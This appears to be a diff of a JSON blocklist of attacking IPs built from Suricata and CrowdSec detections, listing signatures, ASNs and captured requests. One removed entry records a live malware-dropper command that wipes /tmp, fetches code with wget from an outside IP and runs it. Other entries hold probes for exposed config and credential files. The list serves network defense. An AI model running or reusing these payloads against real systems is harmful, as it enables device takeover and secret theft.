@@ -1,205 +1,13 @@
 {
-  "generated_at": "2026-12-20T01:00:00Z",
+  "generated_at": "2026-12-20T13:00:00Z",
   "ttl_days": 7,
   "scope": "suricata",
   "counts": {
-    "total": 95,
-    "v4": 89,
+    "total": 107,
+    "v4": 101,
     "v6": 6
   },
   "items": [
-    {
-      "ip": "143.198.191.7",
-      "family": "v4",
-      "first_seen": "2026-12-13T09:00:00Z",
-      "last_seen": "2026-12-13T09:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA HTTP unable to match response to request"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "143.198.176.0/20"
-    },
-    {
-      "ip": "80.66.66.66",
-      "family": "v4",
-      "first_seen": "2026-12-13T09:00:00Z",
-      "last_seen": "2026-12-13T09:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN NETWORK Incoming Masscan detected"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "209702",
-      "asn_name": "SOLDATOV-AS SOLDATOV ALEXEY VALEREVICH",
-      "asn_prefix": "80.66.66.0/24",
-      "payloads": [
-        "GET /"
-      ]
-    },
-    {
-      "ip": "71.181.104.182",
-      "family": "v4",
-      "first_seen": "2026-12-13T08:00:00Z",
-      "last_seen": "2026-12-13T08:00:00Z",
-      "scenarios": [
-        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "13977",
-      "asn_name": "CTELCO - Fidium",
-      "asn_prefix": "71.181.104.0/22",
-      "payloads": [
-        "GET /identity"
-      ]
-    },
-    {
-      "ip": "137.184.49.161",
-      "family": "v4",
-      "first_seen": "2026-12-13T07:00:00Z",
-      "last_seen": "2026-12-13T07:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Zmap User-Agent (Inbound)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "137.184.48.0/20",
-      "payloads": [
-        "GET /"
-      ]
-    },
-    {
-      "ip": "20.14.94.65",
-      "family": "v4",
-      "first_seen": "2026-12-13T05:00:00Z",
-      "last_seen": "2026-12-13T05:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA HTTP unable to match response to request"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "20.0.0.0/11",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ]
-    },
-    {
-      "ip": "2a06:4880:0000:0000:0000:0000:0000:0021",
-      "family": "v6",
-      "first_seen": "2026-12-13T05:00:00Z",
-      "last_seen": "2026-12-13T05:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Suspicious inbound to MSSQL port 1433"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "211298",
-      "asn_name": "DRIFTNET Driftnet Ltd",
-      "asn_prefix": "2a06:4880::/32"
-    },
-    {
-      "ip": "35.210.107.20",
-      "family": "v4",
-      "first_seen": "2026-12-13T02:00:00Z",
-      "last_seen": "2026-12-13T02:00:00Z",
-      "scenarios": [
-        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 39"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "15169",
-      "asn_name": "GOOGLE - Google LLC",
-      "asn_prefix": "35.210.0.0/16",
-      "tags": [
-        "mwl:cloud=\"gcp\""
-      ]
-    },
-    {
-      "ip": "165.227.147.215",
-      "family": "v4",
-      "first_seen": "2026-12-13T02:00:00Z",
-      "last_seen": "2026-12-13T02:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Zmap User-Agent (Inbound)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "165.227.144.0/20",
-      "payloads": [
-        "GET /aaa9"
-      ]
-    },
-    {
-      "ip": "40.124.84.10",
-      "family": "v4",
-      "first_seen": "2026-12-13T01:00:00Z",
-      "last_seen": "2026-12-13T01:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Zmap User-Agent (Inbound)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "40.124.0.0/16",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /manager/text/list"
-      ]
-    },
-    {
-      "ip": "62.212.45.7",
-      "family": "v4",
-      "first_seen": "2026-12-13T01:00:00Z",
-      "last_seen": "2026-12-13T01:00:00Z",
-      "scenarios": [
-        "suricata/ET EXPLOIT MVPower DVR Shell UCE"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "34797",
-      "asn_name": "SYSTEM-NET System Net Ltd",
-      "asn_prefix": "62.212.32.0/20",
-      "payloads": [
-        "GET /shell?cd+/tmp;rm+-rf+*;wget+102.220.163.30/jaws;sh+/tmp/jaws"
-      ]
-    },
-    {
-      "ip": "64.23.209.168",
-      "family": "v4",
-      "first_seen": "2026-12-13T10:00:00Z",
-      "last_seen": "2026-12-13T10:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA TLS invalid SNI length"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "64.23.192.0/19"
-    },
     {
       "ip": "82.67.177.10",
       "family": "v4",
@@ -1665,6 +1473,7 @@
         "suricata"
       ],
       "asn": "3301",
+      "asn_name": "TELIANET-SWEDEN Telia Company AB",
       "asn_prefix": "217.208.0.0/13",
       "payloads": [
         "POST /cgi-bin/ViewLog.asp"
@@ -1682,6 +1491,7 @@
         "suricata"
       ],
       "asn": "53006",
+      "asn_name": "AS53006 - ALGAR TELECOM S/A",
       "asn_prefix": "177.106.0.0/16",
       "payloads": [
         "POST /cgi-bin/ViewLog.asp"
@@ -1714,9 +1524,427 @@
         "suricata"
       ],
       "asn": "47849",
+      "asn_name": "NETCOMLAN-AS Global Communication Net Plc",
       "asn_prefix": "212.5.32.0/21",
       "payloads": [
         "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "85.203.15.206",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "crowdsec/http-cve-probing",
+        "suricata/ET HUNTING HTTP URI Path Normalization Bypasses & Escapes M1"
+      ],
+      "sources": [
+        "crowdsec",
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "POST /wp-json/batch/v1",
+        "GET /..;/env.production.js"
+      ]
+    },
+    {
+      "ip": "211.248.147.176",
+      "family": "v4",
+      "first_seen": "2026-12-20T10:00:00Z",
+      "last_seen": "2026-12-20T10:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "4766",
+      "asn_name": "KIXS-AS-KR-KR - Korea Telecom",
+      "asn_prefix": "211.248.0.0/16",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "94.236.239.90",
+      "family": "v4",
+      "first_seen": "2026-12-20T09:00:00Z",
+      "last_seen": "2026-12-20T09:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "197304",
+      "asn_name": "DilisGrup Dilis Grup EOOD",
+      "asn_prefix": "94.236.239.0/24",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "208.79.180.75",
+      "family": "v4",
+      "first_seen": "2026-12-20T08:00:00Z",
+      "last_seen": "2026-12-20T08:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "395237",
+      "asn_name": "CENTRIC-IS - CIS",
+      "asn_prefix": "208.79.180.0/24",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "40.124.186.191",
+      "family": "v4",
+      "first_seen": "2026-12-20T08:00:00Z",
+      "last_seen": "2026-12-20T08:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "40.124.0.0/16",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /"
+      ]
+    },
+    {
+      "ip": "190.196.92.148",
+      "family": "v4",
+      "first_seen": "2026-12-20T08:00:00Z",
+      "last_seen": "2026-12-20T08:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "18822",
+      "asn_name": "AS18822 - Manquehuenet",
+      "asn_prefix": "190.196.88.0/21",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "200.233.246.147",
+      "family": "v4",
+      "first_seen": "2026-12-20T08:00:00Z",
+      "last_seen": "2026-12-20T08:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "16735",
+      "asn_name": "AS16735 - ALGAR TELECOM S/A",
+      "asn_prefix": "200.233.192.0/18",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "2a06:4880:0000:0000:0000:0000:0000:001a",
+      "family": "v6",
+      "first_seen": "2026-12-20T05:00:00Z",
+      "last_seen": "2026-12-20T05:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Suspicious inbound to mySQL port 3306"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "211298",
+      "asn_name": "DRIFTNET Driftnet Ltd",
+      "asn_prefix": "2a06:4880::/32"
+    },
+    {
+      "ip": "197.167.204.116",
+      "family": "v4",
+      "first_seen": "2026-12-20T05:00:00Z",
+      "last_seen": "2026-12-20T05:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "24863",
+      "asn_name": "Link Egypt (Link.NET) - Link Egypt (Link.NET)",
+      "asn_prefix": "197.167.204.0/22",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "86.124.92.223",
+      "family": "v4",
+      "first_seen": "2026-12-20T03:00:00Z",
+      "last_seen": "2026-12-20T03:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8708",
+      "asn_name": "DIGI-RO DIGI ROMANIA S.A.",
+      "asn_prefix": "86.120.0.0/13",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "35.210.88.112",
+      "family": "v4",
+      "first_seen": "2026-12-20T03:00:00Z",
+      "last_seen": "2026-12-20T03:00:00Z",
+      "scenarios": [
+        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 42"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "15169",
+      "asn_name": "GOOGLE - Google LLC",
+      "asn_prefix": "35.210.0.0/16",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ]
+    },
+    {
+      "ip": "194.31.135.109",
+      "family": "v4",
+      "first_seen": "2026-12-20T02:00:00Z",
+      "last_seen": "2026-12-20T02:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "58289",
+      "asn_name": "KazNetCom Kazakhstan Network Communication LLP",
+      "asn_prefix": "194.31.135.0/24",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "85.203.15.132",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET WEB_SERVER WEB-PHP phpinfo access"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "GET /phpinfo.php"
+      ]
+    },
+    {
+      "ip": "85.203.15.213",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET WEB_SERVER WEB-PHP phpinfo access"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "HEAD /phpinfo.php"
+      ]
+    },
+    {
+      "ip": "85.203.15.121",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING HTTP URI Path Normalization Bypasses & Escapes M1"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "GET /..;/env.prod.js"
+      ]
+    },
+    {
+      "ip": "85.203.15.217",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING HTTP URI Path Normalization Bypasses & Escapes M1"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "GET /..;/env.js"
+      ]
+    },
+    {
+      "ip": "85.203.15.123",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING HTTP URI Path Normalization Bypasses & Escapes M1"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "GET /..;/env.development.js"
+      ]
+    },
+    {
+      "ip": "85.203.15.140",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING HTTP URI Path Normalization Bypasses & Escapes M1"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "GET /..;/env.dev.js"
+      ]
+    },
+    {
+      "ip": "85.203.15.142",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN SFTP/FTP Password Exposure via sftp-config.json"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "GET /sftp-config.json"
+      ]
+    },
+    {
+      "ip": "85.203.15.125",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET WEB_SERVER Possible SQL Injection SELECT CONCAT in HTTP Request Body"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "POST /wp-json/batch/v1"
+      ]
+    },
+    {
+      "ip": "85.203.15.146",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/SERVER-WEBAPP React Server Components remote code execution attempt"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "POST /"
+      ]
+    },
+    {
+      "ip": "85.203.15.131",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/SERVER-WEBAPP React Server Components remote code execution attempt"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "POST /"
+      ]
+    },
+    {
+      "ip": "85.203.15.117",
+      "family": "v4",
+      "first_seen": "2026-12-20T11:00:00Z",
+      "last_seen": "2026-12-20T11:00:00Z",
+      "scenarios": [
+        "suricata/ET WEB_SERVER WEB-PHP phpinfo access"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "218105",
+      "asn_name": "EXPRESS Express Technologies Ltd",
+      "asn_prefix": "85.203.15.0/24",
+      "payloads": [
+        "GET /html/phpinfo.php"
       ]
     }
   ]
